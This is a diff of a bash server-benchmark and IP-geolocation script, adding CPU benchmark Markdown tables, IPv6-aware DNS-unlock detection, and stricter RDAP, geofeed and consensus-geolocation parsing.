+                    else
+                        printf "### 1.3%s Sequential Disk I/O (dd · %s)\n\n- Read: **%s** · Write: **%s**\n\n" \
+                            "$( ((fio_cnt > 1)) && printf ".%d" "$md_f_idx" || true )" "${md_grp:-disk}" "$(fmt_rate_mbs "$md_dr")" "$(fmt_rate_mbs "$md_dw")"
+                    fi
                 fi
-                printf "| **%s** | %s | %s | **%s** | %s |\n" \
-                    "$( ((cn)) && echo "$fzh" || echo "$fen" )" "$r_d" "$w_d" "$io_d" "$lat_s"
             done
-            printf "\n"
+        fi
+
+        # Multi-Core CPU DeepProbe Markdown Table (for -I offline fallback)
+        if [[ $SKIP_CPUBENCH -eq 0 && "$cp_st" == "ok" ]]; then
+            local md_comp_zh="代码编译 (C11/SSA)" md_comp_en="Code Compile (SSA)"
+            local md_fma_zh="浮点矩阵 (FP32 FMA)" md_fma_en="Dense FP32 (FMA)"
+            local md_aes_zh="密码认证 (AES-GCM)" md_aes_en="Auth Crypto (GCM)"
+            if [[ "$cp_fma_isa" == "Py-FP" ]]; then
+                md_comp_zh="语法编译 (Py-AST)"; md_comp_en="AST Compile (Py)"
+                md_fma_zh="浮点运算 (Py-FP64)"; md_fma_en="Scalar FP64 (Py)"
+            fi
+            if [[ "$cp_aes_isa" == "SHA256" ]]; then
+                md_aes_zh="哈希摘要 (SHA-256)"; md_aes_en="Crypto Hash (SHA2)"
+            fi
+            if ((cn)); then
+                printf "### 1.4 处理器多核深度基准 (%sT%s%s)\n\n" "${cp_threads:-1}" "${cp_fma_isa:+ · $cp_fma_isa}" "${cp_aes_isa:+ · $cp_aes_isa}"
+                printf "| 测试项目 | 单核基准 (1T) | 全核吞吐 (NT) | 多核倍率 |\n"
+                printf "| :--- | :---: | :---: | :---: |\n"
+                printf "| **%s** | %s | **%s** | %s |\n" "$md_comp_zh" \
+                    "$(fmt_compile_rate "$cp_comp_1t")" "$(fmt_compile_rate "$cp_comp_nt")" \
+                    "$(LC_ALL=C awk -v a="$cp_comp_1t" -v b="$cp_comp_nt" 'BEGIN{if(a+0>0)printf "%.2fx",b/a;else printf "-"}')"
+                printf "| **字典压缩 (LZ-Dict)** | %s | **%s** | %s |\n" \
+                    "$(fmt_rate_mbs "$cp_lz_1t")" "$(fmt_rate_mbs "$cp_lz_nt")" \
+                    "$(LC_ALL=C awk -v a="$cp_lz_1t" -v b="$cp_lz_nt" 'BEGIN{if(a+0>0)printf "%.2fx",b/a;else printf "-"}')"
+                printf "| **%s** | %s | **%s** | %s |\n" "$md_fma_zh" \
+                    "$(fmt_flops_rate "$cp_fma_1t")" "$(fmt_flops_rate "$cp_fma_nt")" \
+                    "$(LC_ALL=C awk -v a="$cp_fma_1t" -v b="$cp_fma_nt" 'BEGIN{if(a+0>0)printf "%.2fx",b/a;else printf "-"}')"
+                printf "| **%s** | %s | **%s** | %s |\n\n" "$md_aes_zh" \
+                    "$(fmt_rate_mbs "$cp_aes_1t")" "$(fmt_rate_mbs "$cp_aes_nt")" \
+                    "$(LC_ALL=C awk -v a="$cp_aes_1t" -v b="$cp_aes_nt" 'BEGIN{if(a+0>0)printf "%.2fx",b/a;else printf "-"}')"
+            else
+                printf "### 1.4 Multi-Core CPU Deep Benchmark (%sT%s%s)\n\n" "${cp_threads:-1}" "${cp_fma_isa:+ · $cp_fma_isa}" "${cp_aes_isa:+ · $cp_aes_isa}"
+                printf "| Workload | Single (1T) | Multi (NT) | Scaling |\n"
+                printf "| :--- | :---: | :---: | :---: |\n"
+                printf "| **%s** | %s | **%s** | %s |\n" "$md_comp_en" \
+                    "$(fmt_compile_rate "$cp_comp_1t")" "$(fmt_compile_rate "$cp_comp_nt")" \
+                    "$(LC_ALL=C awk -v a="$cp_comp_1t" -v b="$cp_comp_nt" 'BEGIN{if(a+0>0)printf "%.2fx",b/a;else printf "-"}')"
+                printf "| **Dict Codec (LZ77)** | %s | **%s** | %s |\n" \
+                    "$(fmt_rate_mbs "$cp_lz_1t")" "$(fmt_rate_mbs "$cp_lz_nt")" \
+                    "$(LC_ALL=C awk -v a="$cp_lz_1t" -v b="$cp_lz_nt" 'BEGIN{if(a+0>0)printf "%.2fx",b/a;else printf "-"}')"
+                printf "| **%s** | %s | **%s** | %s |\n" "$md_fma_en" \
+                    "$(fmt_flops_rate "$cp_fma_1t")" "$(fmt_flops_rate "$cp_fma_nt")" \
+                    "$(LC_ALL=C awk -v a="$cp_fma_1t" -v b="$cp_fma_nt" 'BEGIN{if(a+0>0)printf "%.2fx",b/a;else printf "-"}')"
+                printf "| **%s** | %s | **%s** | %s |\n\n" "$md_aes_en" \
+                    "$(fmt_rate_mbs "$cp_aes_1t")" "$(fmt_rate_mbs "$cp_aes_nt")" \
+                    "$(LC_ALL=C awk -v a="$cp_aes_1t" -v b="$cp_aes_nt" 'BEGIN{if(a+0>0)printf "%.2fx",b/a;else printf "-"}')"
+            fi
         fi
 
         # Geekbench 5 Markdown Table + Collapsible 21 Sub-Workloads
         if [[ $SKIP_GB5 -eq 0 && ( -n "$gb_single" || -n "$gb_url" ) ]]; then
             if ((cn)); then
-                printf "### 1.4 Geekbench 5 处理器基准跑分\n\n"
+                printf "### 1.5 Geekbench 5 处理器基准跑分\n\n"
                 printf "| 单核得分 (Single-Core) | 多核得分 (Multi-Core) | 官方核验链接 |\n"
                 printf "| :---: | :---: | :--- |\n"
                 printf "| **%s** | **%s** | %s |\n\n" \
                     "${gb_single:--}" "${gb_multi:--}" "${gb_url:+[查看 Geekbench 官方报告]($gb_url)}"
             else
-                printf "### 1.4 Geekbench 5 CPU Benchmark\n\n"
+                printf "### 1.5 Geekbench 5 CPU Benchmark\n\n"
                 printf "| Single-Core | Multi-Core | Verification Link |\n"
                 printf "| :---: | :---: | :--- |\n"
                 printf "| **%s** | **%s** | %s |\n\n" \
@@ -7581,28 +11025,61 @@ IP_MOD_VERSION="v2026.12.28"
 
 # ----------------------------- DNS Unlock Method Check ------------------------
 check_dns_unlock_method() {
-    local domain="$1"
+    local domain="$1" stack="${2:-4}"
     if [[ -n "$RAW_PROXY" ]] || ! command -v dig >/dev/null 2>&1; then
-        echo "native"
+        printf ''
         return
     fi
+    local qtype="A" ip_re='^[0-9]+\.'
+    if [[ "$stack" == "6" ]]; then
+        qtype="AAAA"
+        ip_re='^[0-9a-fA-F:]+:[0-9a-fA-F:]+$'
+    fi
     local sub="test${RANDOM}${RANDOM}.${domain}"
-    local rand_ans
-    rand_ans=$(dig +short +time=1 +tries=1 "$sub" A 2>/dev/null | grep -E '^[0-9]+\.' | head -n 1)
-    if [[ -n "$rand_ans" ]]; then
+    local rand_raw rand_ok=0 rand_ans=""
+    rand_raw=$(dig +noall +comments +answer +time=1 +tries=1 "$sub" "$qtype" 2>/dev/null || true)
+    if [[ "$rand_raw" =~ status:[[:space:]]*(NXDOMAIN|NOERROR) ]]; then
+        rand_ok=1
+        rand_ans=$(printf '%s\n' "$rand_raw" | awk -v qt="$qtype" 'NF>=5 && $(NF-2)=="IN" && $(NF-1)==qt {print $NF; exit}')
+    fi
+    if [[ -n "$rand_ans" && "$rand_ans" =~ $ip_re ]]; then
         # Exclude domains with official authoritative wildcard DNS (e.g. *.www.reddit.com -> Fastly)
-        local pub_rand
-        pub_rand=$(dig +short +time=1 +tries=1 @1.1.1.1 "$sub" A 2>/dev/null | grep -E '^[0-9]+\.' | head -n 1)
-        [[ -z "$pub_rand" ]] && pub_rand=$(dig +short +time=1 +tries=1 @8.8.8.8 "$sub" A 2>/dev/null | grep -E '^[0-9]+\.' | head -n 1)
-        if [[ -z "$pub_rand" ]]; then
+        # Check ALL reachable public baseline resolvers and only report "dns" when >=1 answered and NONE returned a record.
+        local -a pub_ns=("1.1.1.1" "8.8.8.8")
+        if [[ "$stack" == "6" || ( ${HAS_V4:-1} -eq 0 && ${HAS_V6:-0} -eq 1 ) ]]; then
+            pub_ns=("2606:4700:4700::1111" "2001:4860:4860::8888")
+        fi
+        local ns pub_out pub_ok=0 pub_has_rec=0
+        for ns in "${pub_ns[@]}"; do
+            pub_out=$(dig +noall +comments +answer +time=1 +tries=1 "@${ns}" "$sub" "$qtype" 2>/dev/null || true)
+            if [[ "$pub_out" =~ status:[[:space:]]*(NXDOMAIN|NOERROR) ]]; then
+                ((++pub_ok))
+                if printf '%s\n' "$pub_out" | awk -v qt="$qtype" 'NF>=5 && $(NF-2)=="IN" && $(NF-1)==qt {found=1} END{exit !found}'; then
+                    pub_has_rec=1
+                    break
+                fi
+            fi
+        done
+        if ((pub_ok >= 1 && pub_has_rec == 0)); then
             echo "dns"
             return
         fi
     fi
-    local ip_ans
-    ip_ans=$(dig +short +time=1 +tries=1 "$domain" A 2>/dev/null | grep -E '^[0-9]+\.' | head -n 1)
-    if [[ "$ip_ans" =~ ^(10\.|192\.168\.|172\.(1[6-9]|2[0-9]|3[0-1])\.|198\.1[89]\.) ]]; then
+    local dom_raw dom_ok=0 ip_ans=""
+    dom_raw=$(dig +noall +comments +answer +time=1 +tries=1 "$domain" "$qtype" 2>/dev/null || true)
+    if [[ "$dom_raw" =~ status:[[:space:]]*(NXDOMAIN|NOERROR) ]]; then
+        dom_ok=1
+        ip_ans=$(printf '%s\n' "$dom_raw" | awk -v qt="$qtype" 'NF>=5 && $(NF-2)=="IN" && $(NF-1)==qt {print $NF; exit}')
+    fi
+    if [[ "$qtype" == "A" && "$ip_ans" =~ ^(10\.|192\.168\.|172\.(1[6-9]|2[0-9]|3[0-1])\.|198\.1[89]\.|100\.(6[4-9]|[7-9][0-9]|1[01][0-9]|12[0-7])\.) ]]; then
         echo "dns"
+        return
+    elif [[ "$qtype" == "AAAA" && "${ip_ans,,}" =~ ^(fc|fd|fe[89ab]|64:ff9b:) ]]; then
+        echo "dns"
+        return
+    fi
+    if ((rand_ok == 0 && dom_ok == 0)); then
+        printf ''
         return
     fi
     echo "native"
@@ -7622,8 +11099,8 @@ probe_db_ippure() {
     fi
     local r_ip asn org cc country region city tz lat lon post score is_res
     r_ip=$(jq -r '.ip // empty' <<<"$resp")
-    # Ensure response matches target IP
-    [[ -n "$r_ip" && "${r_ip,,}" != "${ip,,}" ]] && return 0
+    # Ensure response canonically matches target IP (handles compressed vs uncompressed IPv6)
+    same_canonical_ip "$r_ip" "$ip" || return 0
     asn=$(jq -r '.asn // empty' <<<"$resp")
     org=$(jq -r '.asOrganization // empty' <<<"$resp")
     cc=$(jq -r '.countryCode // empty' <<<"$resp")
@@ -7674,16 +11151,22 @@ probe_db_ipforai() {
     if [[ -z "$resp" ]] || ! jq -e '.ip' >/dev/null 2>&1 <<<"$resp"; then
         return 0
     fi
+    local r_ip
+    r_ip=$(jq -r '.ip // empty' <<<"$resp")
+    same_canonical_ip "$r_ip" "$ip" || return 0
 
     jq -r '
         def s(x): if x == null then "" else (x|tostring|gsub("[\r\n]"; " ")) end;
-        "asn=" + s(.asn.asn),
-        "org=" + s(.asn.asName),
-        "as_org=" + s(.asMetadata.description // .ownershipProfile.asnEntity.name // .asn.asName // .peeringdbMetadata.name),
+        (if (.asn | type) == "object" then .asn.asn else .asn end) as $asn_v |
+        (if (.asn | type) == "object" then .asn.asName else null end) as $asn_nm |
+        "asn=" + s($asn_v),
+        "org=" + s($asn_nm),
+        "as_org=" + s(.asMetadata.description // .ownershipProfile.asnEntity.name // $asn_nm // .peeringdbMetadata.name),
         "rdap_org=" + (s(.rdapProfile.orgName) | sub("[[:space:]]+(?i:administrator|admin|abuse|noc|technical|tech|contact|role|manager)$"; "")),
         "rdap_pfx=" + s(.rdapProfile.prefix),
         "cc=" + s(.geo.countryCode),
-        "reg_cc=" + s(.geo.registeredCountryCode // .rdapProfile.countryCode // .asMetadata.countryCode),
+        "reg_cc=" + s(.geo.registeredCountryCode // .rdapProfile.countryCode),
+        "as_cc=" + s(.asMetadata.countryCode),
         "country_en=" + s(.geo.countryName),
         "country_zh=" + s(.geo.countryNameZh),
         "region_en=" + s(.geo.region),
@@ -7694,16 +11177,24 @@ probe_db_ipforai() {
         "lon=" + s(.geo.longitude),
         "post=" + s(.geo.zipCode),
         "tz=" + s(.geo.timezone),
-        "ptr=" + s(.rdnsProfile.hostname),
+        "ptr=" + (if ((.rdnsProfile | type) == "object" and (.rdnsProfile.available != false)) then s(.rdnsProfile.hostname) else "" end),
+        "ptr_checked=" + (if ((.rdnsProfile | type) == "object" and (.rdnsProfile.available != false) and ((.rdnsProfile.hasPtr == false) or ((.rdnsProfile | has("hostname")) and (.rdnsProfile.hasPtr != true) and ((.rdnsProfile.hostname | type) == "string" or .rdnsProfile.available == true)))) then "1" else "" end),
         "net_type=" + s(.networkProfile.ipType),
         "access_type=" + s(.accessProfile.accessType),
         "as_cat=" + s(.asMetadata.category // .peeringdbMetadata.category // .ownershipProfile.asnEntity.category),
         "dual_isp=" + s(.ownershipProfile.dualIspStatus),
+        "px_avail=" + (if ((.riskProfile | type) == "object" and (.riskProfile.available | type) == "boolean") then (.riskProfile.available | tostring) else "" end),
         "px_is_proxy=" + s(.riskProfile.isProxy),
         "px_type=" + s(.riskProfile.proxyType),
         "px_usage=" + s(.riskProfile.usageType),
         "px_threat=" + s(.riskProfile.threat),
         "px_risk=" + s(.riskProfile.riskLevel),
+        "ab_avail=" + s(if (.abuseProfile | type) == "object" then ((.abuseProfile.spamhausDrop.available == true) or (.abuseProfile.threatLists.available == true)) else "" end),
+        "ab_hit=" + s(if (.abuseProfile | type) == "object" then (
+            if (.abuseProfile.spamhausDrop.matched == true) or (.abuseProfile.threatLists.matched == true) then "true"
+            elif (.abuseProfile.spamhausDrop.matched == false) or (.abuseProfile.threatLists.matched == false) then "false"
+            else "" end
+        ) else "" end),
         "env_score=" + s(.score.environmentScore),
         "env_label=" + s(.score.levelLabel),
         "sub_org=" + s(.ownershipProfile.subnetEntity.name),
@@ -7798,7 +11289,9 @@ ip_in_cidr_list() {
         slash = index(line, "/")
         if (slash <= 0) next
         net = substr(line, 1, slash - 1)
-        plen = substr(line, slash + 1) + 0
+        plen_s = substr(line, slash + 1)
+        if (plen_s !~ /^[0-9]+$/) next
+        plen = plen_s + 0
         if (is_v6) {
             if (index(net, ":") == 0 || plen < 0 || plen > 128) next
             if (v6_to_bin(net, nb)) {
@@ -7963,7 +11456,9 @@ resolve_rfc8805_geofeed_entry() {
         slash = index(pfx, "/")
         if (slash <= 0) next
         net = substr(pfx, 1, slash - 1)
-        plen = substr(pfx, slash + 1) + 0
+        plen_s = substr(pfx, slash + 1)
+        if (plen_s !~ /^[0-9]+$/) next
+        plen = plen_s + 0
         matched = 0
         if (is_v6) {
             if (index(net, ":") > 0 && plen >= 0 && plen <= 128 && plen >= best_plen) {
@@ -7987,9 +11482,12 @@ resolve_rfc8805_geofeed_entry() {
             sub(/^[A-Za-z][A-Za-z]-/, "", reg)
             cty = (nf >= 4 ? trim(f[4]) : "")
             pst = (nf >= 5 ? trim(f[5]) : "")
+            best_plen = plen
             if (cc != "" || cty != "") {
-                best_plen = plen
                 best_out = cc "|" reg "|" cty "|" pst
+            } else {
+                # RFC 8805 Section 2.1.1.2: empty fields on a more-specific prefix suppress parent inheritance
+                best_out = ""
             }
         }
     }
@@ -8292,9 +11790,12 @@ resolve_consensus_geo_tuple() {
         c_reg = $4; c_cty = $5; c_pst = $6; c_lat = $7; c_lon = $8; c_tz = $9
         c_rzh = (NF >= 10 ? $10 : ""); c_czh = (NF >= 11 ? $11 : "")
         if (c_cty == "" && !is_num_coord(c_lat, c_lon)) next
+        # Never allow a conflicting foreign-country tuple to pollute consensus_cc geolocation
+        if (TCC != "" && c_cc != "" && c_cc != TCC) next
         n++
         src[n] = $1; wt[n] = ($2 + 0 > 0 ? $2 + 0 : 1.0)
         cc[n] = c_cc; reg[n] = c_reg; cty[n] = c_cty; nc[n] = norm_city(c_cty)
+        nreg[n] = norm_city(c_reg)
         pst[n] = c_pst; lat[n] = c_lat; lon[n] = c_lon; tz[n] = c_tz
         rzh[n] = c_rzh; czh[n] = c_czh
         if (TCC != "" && c_cc == TCC) {
@@ -8322,7 +11823,12 @@ resolve_consensus_geo_tuple() {
             placed = 0
             for (c = 1; c <= n_cl; c++) {
                 rep = cl_rep[c]
-                if ((nc[i] != "" && nc[i] == nc[rep]) || close_coords(lat[i], lon[i], lat[rep], lon[rep], 0.58)) {
+                same_name = (nc[i] != "" && nc[i] == nc[rep])
+                # Do not merge same-named cities in different states/provinces (e.g. Springfield IL vs Springfield MA)
+                if (same_name && nreg[i] != "" && nreg[rep] != "" && nreg[i] != nreg[rep] && !close_coords(lat[i], lon[i], lat[rep], lon[rep], 0.58)) {
+                    same_name = 0
+                }
+                if (same_name || close_coords(lat[i], lon[i], lat[rep], lon[rep], 0.58)) {
                     cl_id[k] = c
                     cl_score[c] += wt[i]
                     placed = 1
@@ -8374,19 +11880,22 @@ resolve_consensus_geo_tuple() {
         o_tz  = tz[anc]
         o_rzh = rzh[anc]; o_czh = czh[anc]
 
-        if (best_c == gf_matched_c && gf_post != "" && o_pst == "") o_pst = gf_post
+        if (best_c == gf_matched_c && gf_post != "" && o_pst == "" && (gf_nc == "" || gf_nc == nc[anc])) o_pst = gf_post
 
-        # Fill any missing attributes STRICTLY from members inside the SAME winning cluster
+        # Fill missing attributes ONLY from members matching the anchor city (never mix Newark zh/postal into New York)
         for (k = 1; k <= m; k++) {
             if (cl_id[k] != best_c) continue
             i = valid[k]
-            if (o_reg == "" && reg[i] != "") o_reg = reg[i]
-            if (o_cty == "" && cty[i] != "") o_cty = cty[i]
-            if (o_pst == "" && pst[i] != "") o_pst = pst[i]
+            same_anc_city = (nc[anc] == "" || nc[i] == nc[anc])
+            if (same_anc_city && (nreg[anc] == "" || nreg[i] == "" || nreg[i] == nreg[anc])) {
+                if (o_reg == "" && reg[i] != "") o_reg = reg[i]
+                if (o_cty == "" && cty[i] != "") o_cty = cty[i]
+                if (o_pst == "" && pst[i] != "") o_pst = pst[i]
+                if (o_rzh == "" && rzh[i] != "") o_rzh = rzh[i]
+                if (o_czh == "" && czh[i] != "") o_czh = czh[i]
+            }
             if (o_lat == "" && is_num_coord(lat[i], lon[i])) { o_lat = lat[i]; o_lon = lon[i] }
             if (o_tz  == "" && tz[i] != "")  o_tz = tz[i]
-            if (o_rzh == "" && rzh[i] != "") o_rzh = rzh[i]
-            if (o_czh == "" && czh[i] != "") o_czh = czh[i]
         }
         printf "%s|%s|%s|%s|%s|%s|%s|%s\n", o_reg, o_cty, o_pst, o_lat, o_lon, o_tz, o_rzh, o_czh
     }')
@@ -8409,22 +11918,31 @@ resolve_consensus_geo_tuple() {
     printf '%s|%s|%s|%s|%s|%s\n' "$disp_reg" "$disp_cty" "$o_pst" "$o_lat" "$o_lon" "$o_tz"
 }
 
-# Determine Native IP (1) vs Broadcast/Anycast IP (0) strictly from authoritative
-# 5-RIR delegation/RDAP/WHOIS records, active BGP Anycast prefix tables, and
-# primary GeoIP consensus — zero reliance on third-party broadcast flags (e.g. IPPure/IPForAI).
-# Args: <actual_cc> <rir_cc> <sub_reg_cc> <auth_status_chk> <bgp_anycast>
+# Determine Native IP (1), Broadcast/Anycast IP (0), or Unverified (-1) strictly from
+# authoritative 5-RIR delegation/RDAP/WHOIS records, active BGP Anycast prefix tables, and
+# primary GeoIP consensus — never fabricates Native IP when registration or GeoIP data is missing.
+# Args: <actual_cc> <rir_cc> <sub_reg_cc> <auth_status_chk> <bgp_anycast> [fallback_reg_cc]
 resolve_is_native_ip() {
-    local _cc="$1" _rir_cc="$2" _sub_cc="$3" _auth_st="$4" _bgp_any="$5"
+    local _cc="${1^^}" _rir_cc="${2^^}" _sub_cc="${3^^}" _auth_st="$4" _bgp_any="$5" _fb_reg="${6:-}"
+    _fb_reg="${_fb_reg^^}"
 
     if [[ "${_auth_st^^}" == *"ANYCAST"* || "$_bgp_any" == "1" ]]; then
         printf '0'
         return 0
     fi
+    [[ "$_sub_cc" =~ ^(EU|ZZ|XX|AP)$ ]] && _sub_cc=""
+    [[ "$_rir_cc" =~ ^(EU|ZZ|XX|AP)$ ]] && _rir_cc=""
+    [[ "$_fb_reg" =~ ^(EU|ZZ|XX|AP)$ ]] && _fb_reg=""
+    [[ "$_cc" =~ ^(EU|ZZ|XX|AP)$ ]] && _cc=""
+
     # Longest-prefix authoritative RIR registration wins: an officially registered child subnet
-    # (RDAP/WHOIS inetnum/inet6num country) overrides parent LIR corporate headquarters country
-    # (e.g. a US-incorporated LIR assigning a GB RIPE subnet physically routed in GB).
-    local _eff_reg_cc="${_sub_cc:-$_rir_cc}"
-    if [[ -n "$_eff_reg_cc" && -n "$_cc" && "$_eff_reg_cc" != "$_cc" ]]; then
+    # (RDAP/WHOIS inetnum/inet6num country) overrides parent LIR corporate headquarters country.
+    local _eff_reg_cc="${_sub_cc:-${_rir_cc:-$_fb_reg}}"
+    if [[ -z "$_eff_reg_cc" || -z "$_cc" ]]; then
+        printf '%s' '-1'
+        return 0
+    fi
+    if [[ "$_eff_reg_cc" != "$_cc" ]]; then
         printf '0'
         return 0
     fi
@@ -8439,11 +11957,10 @@ probe_authoritative_rir() {
     rir_fetch() {
         local url="$1" tm="${2:-10}" res=""
         if [[ -n "${RAW_PROXY:-}" && -n "${PROXY_REMOTE:-}" ]]; then
-            res=$(curl -q -A "$UA_CHROME" ${USE_NIC:+--interface "$USE_NIC"} -x "$PROXY_REMOTE" -fsSL --connect-timeout 4 --max-time "$tm" --retry 1 "$url" 2>/dev/null || true)
+            res=$(curl -q -A "$UA_CHROME" --noproxy '' ${USE_NIC:+--interface "$USE_NIC"} -x "$PROXY_REMOTE" -fsSL --connect-timeout 4 --max-time "$tm" --retry 1 "$url" 2>/dev/null || true)
         elif [[ -n "${USE_NIC:-}" ]]; then
             res=$(curl -q -A "$UA_CHROME" --noproxy '*' --interface "$USE_NIC" -fsSL --connect-timeout 4 --max-time "$tm" --retry 1 "$url" 2>/dev/null || true)
-        fi
-        if [[ -z "$res" || "$res" != *"{"* ]]; then
+        else
             res=$(curl -q -A "$UA_CHROME" -fsSL --connect-timeout 4 --max-time "$tm" --retry 1 "$url" 2>/dev/null || true)
         fi
         [[ -n "$res" && "$res" == *"{"* ]] && printf '%s' "$res" || true
@@ -8452,14 +11969,18 @@ probe_authoritative_rir() {
     rir_fetch_raw() {
         local url="$1" tm="${2:-5}" res=""
         if [[ -n "${RAW_PROXY:-}" && -n "${PROXY_REMOTE:-}" ]]; then
-            res=$(curl -q -A "$UA_CHROME" ${USE_NIC:+--interface "$USE_NIC"} -x "$PROXY_REMOTE" -fsSL --connect-timeout 3 --max-time "$tm" "$url" 2>/dev/null || true)
+            res=$(curl -q -A "$UA_CHROME" --noproxy '' ${USE_NIC:+--interface "$USE_NIC"} -x "$PROXY_REMOTE" -fsSL --connect-timeout 3 --max-time "$tm" "$url" 2>/dev/null || true)
         elif [[ -n "${USE_NIC:-}" ]]; then
             res=$(curl -q -A "$UA_CHROME" --noproxy '*' --interface "$USE_NIC" -fsSL --connect-timeout 3 --max-time "$tm" "$url" 2>/dev/null || true)
-        fi
-        if [[ -z "$res" ]]; then
+        else
             res=$(curl -q -A "$UA_CHROME" -fsSL --connect-timeout 3 --max-time "$tm" "$url" 2>/dev/null || true)
         fi
         [[ -n "$res" ]] && printf '%s' "$res" || true
+    }
+
+    _is_valid_rdap_obj() {
+        local payload="$1"
+        [[ -n "$payload" ]] && jq -e 'type == "object" and (has("errorCode") | not) and (has("handle") or has("startAddress") or has("endAddress") or has("startAutnum") or has("cidr0_cidrs") or has("port43") or has("entities"))' >/dev/null 2>&1 <<<"$payload"
     }
 
     # Wave 1: Query official RIPE NCC RIS/RIR/WHOIS/History, 5-RIR RDAP, RIR DNS mirror & BGP Anycast table in parallel
@@ -8481,10 +12002,10 @@ probe_authoritative_rir() {
     (
         local rdap_ip=""
         rdap_ip=$(rir_fetch "https://rdap.arin.net/registry/ip/${ip}" 10)
-        if [[ -z "$rdap_ip" ]]; then
+        if ! _is_valid_rdap_obj "$rdap_ip"; then
             rdap_ip=$(rir_fetch "https://rdap.db.ripe.net/ip/${ip}" 8)
         fi
-        [[ -n "$rdap_ip" ]] && printf '%s' "$rdap_ip" >"$sub_dir/rdap_ip_raw"
+        _is_valid_rdap_obj "$rdap_ip" && printf '%s' "$rdap_ip" >"$sub_dir/rdap_ip_raw"
     ) &
     (
         local ac_url="https://raw.githubusercontent.com/bgptools/anycast-prefixes/master/anycatch-v4-prefixes.txt"
@@ -8506,16 +12027,53 @@ probe_authoritative_rir() {
     fi
     wait
 
-    local bgp_pfx="" cur_asn=""
+    local bgp_pfx="" cur_asn="" asn_confirmed_unassigned=0
     if [[ -s "$sub_dir/net_raw" ]]; then
         bgp_pfx=$(jq -r '.data.prefix // empty' <"$sub_dir/net_raw" 2>/dev/null || true)
         cur_asn=$(jq -r '.data.asns[0] // empty' <"$sub_dir/net_raw" 2>/dev/null || true)
+        if [[ -z "$cur_asn" ]] && jq -e '.status == "ok" and (.data.asns | type == "array") and (.data.asns | length == 0)' <"$sub_dir/net_raw" >/dev/null 2>&1; then
+            asn_confirmed_unassigned=1
+        fi
     fi
     if [[ -z "$cur_asn" && -s "$sub_dir/whois_raw" ]]; then
         cur_asn=$(jq -r '[.data.irr_records[]?[]? | select((.key|ascii_downcase)=="origin") | (.value|tostring|sub("^(?i:AS)";""))][0] // empty' <"$sub_dir/whois_raw" 2>/dev/null || true)
     fi
 
-    # Extract chronological BGP hops covering the exact IP
+    # Pre-parse Team Cymru DNS TXT before Wave 2 so Cymru-only ASNs still receive AS-name & RDAP autnum lookups
+    local cymru_asn="" cymru_pfx="" cymru_cc="" cymru_rir="" cymru_date=""
+    if [[ -s "$sub_dir/cymru_orig_raw" ]]; then
+        IFS='|' read -r cymru_asn cymru_pfx cymru_cc cymru_rir cymru_date < <(
+            LC_ALL=C awk -F'\\|' '
+            {
+                gsub(/^[" \t]+|[" \t\r]+$/, "", $0)
+                n = split($0, f, "\\|")
+                if (n < 3) next
+                for (i = 1; i <= n; i++) gsub(/^[ \t]+|[ \t]+$/, "", f[i])
+                split(f[2], pf, "/")
+                plen = (pf[2] ~ /^[0-9]+$/ ? pf[2] + 0 : -1)
+                if (plen > best_plen) {
+                    best_plen = plen
+                    split(f[1], as_arr, " ")
+                    asn = as_arr[1]
+                    sub(/^[Aa][Ss]/, "", asn)
+                    pfx = f[2]
+                    cc = toupper(f[3])
+                    rir = tolower(f[4])
+                    if (rir == "ripencc") rir = "RIPE"
+                    else if (rir != "") rir = toupper(rir)
+                    dt = (n >= 5 && f[5] ~ /^[0-9]{4}-[0-9]{2}-[0-9]{2}$/ && f[5] !~ /^1970/ ? f[5] : "")
+                }
+            }
+            BEGIN { best_plen = -2 }
+            END { if (best_plen >= -1) printf "%s|%s|%s|%s|%s\n", asn, pfx, cc, rir, dt }' <"$sub_dir/cymru_orig_raw"
+        )
+    fi
+    cur_asn="${cur_asn#[Aa][Ss]}"
+    [[ -z "$cur_asn" && "$cymru_asn" =~ ^[0-9]+$ ]] && cur_asn="$cymru_asn"
+    [[ -n "$cur_asn" ]] && asn_confirmed_unassigned=0
+    [[ -z "$bgp_pfx" && -n "$cymru_pfx" ]] && bgp_pfx="$cymru_pfx"
+
+    # Extract chronological BGP hops covering the exact IP (preserving multi-month routing gaps)
     local raw_hops="[]"
     if [[ -s "$sub_dir/rhist_raw" ]]; then
         raw_hops=$(jq -c --arg q "$ip" '
@@ -8528,7 +12086,7 @@ probe_authoritative_rir() {
             (if $is_v6 then 64 else 24 end) as $max_plen |
             (if $is_v6 then 8 else 15 end) as $min_peers |
             [ (.data.by_origin // [])[] |
-              .origin as $asn |
+              (.origin | tostring | sub("^(?i:AS)"; "")) as $asn |
               .prefixes[] |
               .prefix as $pfx |
               ((.prefix | split("/")[1] // "0") | tonumber? // 0) as $plen |
@@ -8544,7 +12102,7 @@ probe_authoritative_rir() {
               ) | .[] | { asn: $asn, pfx: $pfx, plen: $plen, start: .s, end: .e }
             ] | sort_by(.start, .plen, .end)
             | reduce .[] as $item ([];
-                if (length > 0 and .[-1].asn == $item.asn) then
+                if (length > 0 and .[-1].asn == $item.asn and (ym($item.start) - ym(.[-1].end)) <= 1) then
                     (if $item.end > .[-1].end or ($item.end == .[-1].end and $item.plen >= .[-1].plen) then
                         .[-1].pfx = $item.pfx | .[-1].plen = $item.plen
                      else . end) |
@@ -8564,7 +12122,7 @@ probe_authoritative_rir() {
                 ($cur + { end: (if $clamped_end < $cur.start then $cur.start else $clamped_end end) })
               ]
             | reduce .[] as $item ([];
-                if (length > 0 and .[-1].asn == $item.asn) then
+                if (length > 0 and .[-1].asn == $item.asn and (ym($item.start) - ym(.[-1].end)) <= 1) then
                     (if $item.end > .[-1].end or ($item.end == .[-1].end and $item.plen >= .[-1].plen) then
                         .[-1].pfx = $item.pfx | .[-1].plen = $item.plen
                      else . end) |
@@ -8601,10 +12159,10 @@ probe_authoritative_rir() {
         (
             local rdap_as=""
             rdap_as=$(rir_fetch "https://rdap.arin.net/registry/autnum/${cur_asn}" 10)
-            if [[ -z "$rdap_as" ]]; then
+            if ! _is_valid_rdap_obj "$rdap_as"; then
                 rdap_as=$(rir_fetch "https://rdap.db.ripe.net/autnum/${cur_asn}" 8)
             fi
-            [[ -n "$rdap_as" ]] && printf '%s' "$rdap_as" >"$sub_dir/rdap_as_raw"
+            _is_valid_rdap_obj "$rdap_as" && printf '%s' "$rdap_as" >"$sub_dir/rdap_as_raw"
         ) &
     fi
     wait
@@ -8638,35 +12196,6 @@ probe_authoritative_rir() {
             ' <"$sub_dir/alloc_raw" 2>/dev/null || true
         )
     fi
-    local cymru_asn="" cymru_pfx="" cymru_cc="" cymru_rir="" cymru_date=""
-    if [[ -s "$sub_dir/cymru_orig_raw" ]]; then
